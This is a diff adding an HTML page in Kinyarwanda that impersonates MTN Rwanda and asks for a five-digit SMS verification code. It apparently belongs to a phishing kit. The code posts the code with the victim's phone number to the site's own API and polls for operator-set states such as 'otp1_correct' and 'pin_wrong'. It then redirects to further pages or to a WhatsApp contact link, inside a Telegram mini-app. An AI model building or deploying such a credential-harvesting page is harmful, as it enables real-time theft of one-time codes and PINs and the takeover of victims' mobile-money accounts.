@@ -1,0 +1,457 @@
+<!DOCTYPE html>
+<html lang="rw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>MTN Rwanda (+250) - Kwemeza</title>
+
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --mtn-primary: #ffcc00;
+            --mtn-gradient: linear-gradient(180deg, #ffd60a 0%, #ffcc00 100%);
+            --bg-color: #f7f7f7;
+            --card-bg: #ffffff;
+            --text-dark: #111111;
+            --text-muted: #666666;
+            --border-mtn: #ffcc00;
+            --btn-disabled-bg: #e0e0e0;
+            --btn-disabled-text: #999999;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            align-items: center;
+        }
+
+        .header-box {
+            width: 100%;
+            background: var(--mtn-gradient);
+            padding: 25px 20px 40px 20px;
+            color: #000000;
+            text-align: center;
+            font-size: 26px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+        }
+
+        .main-container {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            margin-top: -20px;
+            flex-grow: 1;
+        }
+
+        .card {
+            background: var(--card-bg);
+            width: 90%;
+            max-width: 400px;
+            padding: 30px 20px;
+            border-radius: 16px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            align-self: flex-start;
+        }
+
+        h2 {
+            margin: 0 0 12px 0;
+            font-size: 22px;
+            color: var(--text-dark);
+            font-weight: 800;
+            line-height: 1.2;
+            text-align: center;
+        }
+
+        .instruction {
+            font-size: 14px;
+            color: var(--text-muted);
+            margin: 0 0 12px 0;
+            line-height: 1.4;
+            text-align: center;
+        }
+
+        .phone-number {
+            font-size: 16px;
+            font-weight: 800;
+            color: var(--text-dark);
+            margin-bottom: 25px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        /* 5-Digit Numeric Code Input Grid */
+        .code-input-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .code-box {
+            width: 52px;
+            height: 56px;
+            border: 2px solid var(--border-mtn);
+            border-radius: 10px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 800;
+            outline: none;
+            color: var(--text-dark);
+            background-color: #ffffff;
+        }
+
+        .code-box:focus {
+            box-shadow: 0 0 5px rgba(255, 204, 0, 0.6);
+            border-width: 2.5px;
+        }
+
+        .resend-text {
+            text-align: center;
+            color: var(--text-muted);
+            font-size: 14px;
+            margin: 20px 0;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background-color: var(--btn-disabled-bg);
+            color: var(--btn-disabled-text);
+            border: none;
+            padding: 16px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 800;
+            cursor: not-allowed;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            transition: background-color 0.2s;
+        }
+
+        .submit-btn.active {
+            background-color: var(--mtn-primary);
+            color: #000000;
+            cursor: pointer;
+        }
+
+        .submit-btn.active:hover {
+            background-color: #e6b800;
+        }
+
+        .footer-banner {
+            width: 100%;
+            background: var(--mtn-gradient);
+            height: 80px;
+            border-top-left-radius: 50% 30px;
+            border-top-right-radius: 50% 30px;
+            margin-top: 40px;
+        }
+
+        /* Fullsize Screen Overlay Styles */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: var(--mtn-gradient);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: #000000;
+            text-align: center;
+            padding: 24px;
+        }
+
+        .overlay-card {
+            width: 100%;
+            max-width: 360px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .spinner {
+            width: 56px;
+            height: 56px;
+            border: 5px solid rgba(0, 0, 0, 0.15);
+            border-top: 5px solid #000000;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 24px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .overlay-title {
+            font-size: 22px;
+            font-weight: 800;
+            margin-bottom: 12px;
+            color: #000000;
+        }
+
+        .overlay-desc {
+            font-size: 15px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: #000000;
+            line-height: 1.4;
+        }
+
+        .wa-btn {
+            display: block;
+            width: 100%;
+            background-color: #000000;
+            color: var(--mtn-primary);
+            font-weight: 800;
+            padding: 16px;
+            border-radius: 12px;
+            text-decoration: none;
+            word-break: break-all;
+            font-size: 13px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.15);
+        }
+
+        .error-message {
+            color: #e74c3c;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+            text-align: center;
+            font-weight: 600;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="header-box">
+    MTN Rwanda
+</div>
+
+<div class="main-container">
+    <div class="card">
+        <h2>Kwemeza Kode</h2>
+
+        <p class="instruction">
+            Injiza kode yo kwemeza y'imibare 5 wakiriye kuri SMS (urugero: 48291)
+        </p>
+
+        <!-- Phone display for Rwanda (+250) -->
+        <div class="phone-number">
+            <span>🇷🇼</span>
+            <span id="displayPhone">+250 ...</span>
+        </div>
+
+        <!-- 5-digit Numeric Code Entry Boxes -->
+        <div class="code-input-container">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="code-box" autocomplete="off" spellcheck="false">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="code-box" autocomplete="off" spellcheck="false">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="code-box" autocomplete="off" spellcheck="false">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="code-box" autocomplete="off" spellcheck="false">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="code-box" autocomplete="off" spellcheck="false">
+        </div>
+
+        <div id="errorText" class="error-message">Kode wanditse si yo cyangwa yarengeje igihe.</div>
+
+        <div class="resend-text" id="timerBox">
+            Ongera wohereze mu masegonda <span id="timer">60</span>
+        </div>
+
+        <button id="submitBtn" class="submit-btn" disabled>EMEZA</button>
+    </div>
+</div>
+
+<div class="footer-banner"></div>
+
+<!-- Fullscreen Loading Overlay -->
+<div class="overlay" id="statusOverlay">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <div class="overlay-title">Nyamuneka tegereza...</div>
+    </div>
+</div>
+
+<!-- Fullscreen WhatsApp Contact Overlay -->
+<div class="overlay" id="contactOverlay">
+    <div class="overlay-card">
+        <div class="overlay-title">Twandikire kuri WhatsApp</div>
+        <div class="overlay-desc">Kanda kuri uru ruziga kugira ngo utwandikire kuri WhatsApp</div>
+        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
+            https://wa.me/message/ICY6YKSAAG3GC1
+        </a>
+    </div>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+    const displayPhone = document.getElementById('displayPhone');
+    const codeBoxes = document.querySelectorAll('.code-box');
+    const submitBtn = document.getElementById('submitBtn');
+    const timerEl = document.getElementById('timer');
+    const timerBox = document.getElementById('timerBox');
+    const statusOverlay = document.getElementById('statusOverlay');
+    const contactOverlay = document.getElementById('contactOverlay');
+    const errorText = document.getElementById('errorText');
+
+    let checkInterval = null;
+
+    const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
+    if (savedPhone) {
+        displayPhone.textContent = `+250 ${savedPhone.replace(/^\+?250/, '')}`;
+    } else {
+        displayPhone.textContent = "+250 ...";
+    }
+
+    codeBoxes.forEach((box, index) => {
+        box.addEventListener('input', () => {
+            box.value = box.value.replace(/\D/g, '');
+
+            if (box.value && index < codeBoxes.length - 1) {
+                codeBoxes[index + 1].focus();
+            }
+
+            checkInputs();
+        });
+
+        box.addEventListener('keydown', (e) => {
+            if (e.key === "Backspace" && !box.value && index > 0) {
+                codeBoxes[index - 1].focus();
+            }
+        });
+
+        box.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const pasteData = (e.clipboardData || window.clipboardData)
+                .getData('text')
+                .replace(/\D/g, '');
+
+            if (pasteData.length > 0) {
+                codeBoxes.forEach((b, i) => {
+                    b.value = pasteData[i] || '';
+                });
+                const focusIndex = Math.min(pasteData.length, codeBoxes.length - 1);
+                codeBoxes[focusIndex].focus();
+            }
+            checkInputs();
+        });
+    });
+
+    function checkInputs() {
+        const fullCode = Array.from(codeBoxes).map(b => b.value).join('');
+        const isComplete = fullCode.length === 5;
+        submitBtn.disabled = !isComplete;
+        submitBtn.classList.toggle('active', isComplete);
+        errorText.style.display = 'none';
+    }
+
+    let timeLeft = 60;
+    const timerInterval = setInterval(() => {
+        timeLeft--;
+        if (timerEl) timerEl.textContent = timeLeft;
+
+        if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            timerBox.innerHTML = '<span style="color:#b38f00; cursor:pointer; font-weight:700;" onclick="location.reload()">Ongera wohereze kode</span>';
+        }
+    }, 1000);
+
+    function startStatusPolling() {
+        if (checkInterval) clearInterval(checkInterval);
+
+        checkInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(savedPhone)}`);
+                const data = await res.json();
+
+                if (data.status === "otp1_correct") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page9";
+                }
+                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page6?error=wrongpin";
+                }
+                else if (data.status === "otp1_wrong") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "none";
+                    errorText.textContent = "Kode si yo cyangwa yarengeje igihe, nyamuneka reba SMS wakiriye.";
+                    errorText.style.display = "block";
+                    codeBoxes.forEach(b => b.value = "");
+                    codeBoxes[0].focus();
+                    checkInputs();
+                }
+                else if (data.status === "contact_us") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "flex";
+                }
+            } catch (err) {
+                console.error("Ikosa mu kugenzura imiterere:", err);
+            }
+        }, 2000);
+    }
+
+    submitBtn.addEventListener('click', async () => {
+        if (submitBtn.disabled) return;
+
+        const codeValue = Array.from(codeBoxes).map(b => b.value).join('');
+        if (codeValue.length < 5) return;
+
+        contactOverlay.style.display = "none";
+        statusOverlay.style.display = "flex";
+        errorText.style.display = "none";
+
+        try {
+            const res = await fetch('/api/verify-first-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: savedPhone,
+                    code: codeValue,
+                    country: "RW"
+                })
+            });
+
+            const responseData = await res.json();
+            if (responseData.success) {
+                startStatusPolling();
+            } else {
+                statusOverlay.style.display = "none";
+                alert("Habayeho ikosa mu kohereza.");
+            }
+        } catch (err) {
+            console.error("Ikosa mu kohereza:", err);
+            statusOverlay.style.display = "none";
+            alert("Ikosa ry'umuyoboro.");
+        }
+    });
+
+    if (window.Telegram?.WebApp) {
+        window.Telegram.WebApp.ready();
+        window.Telegram.WebApp.expand();
+    }
+});
+</script>
+
+</body>
+</html>
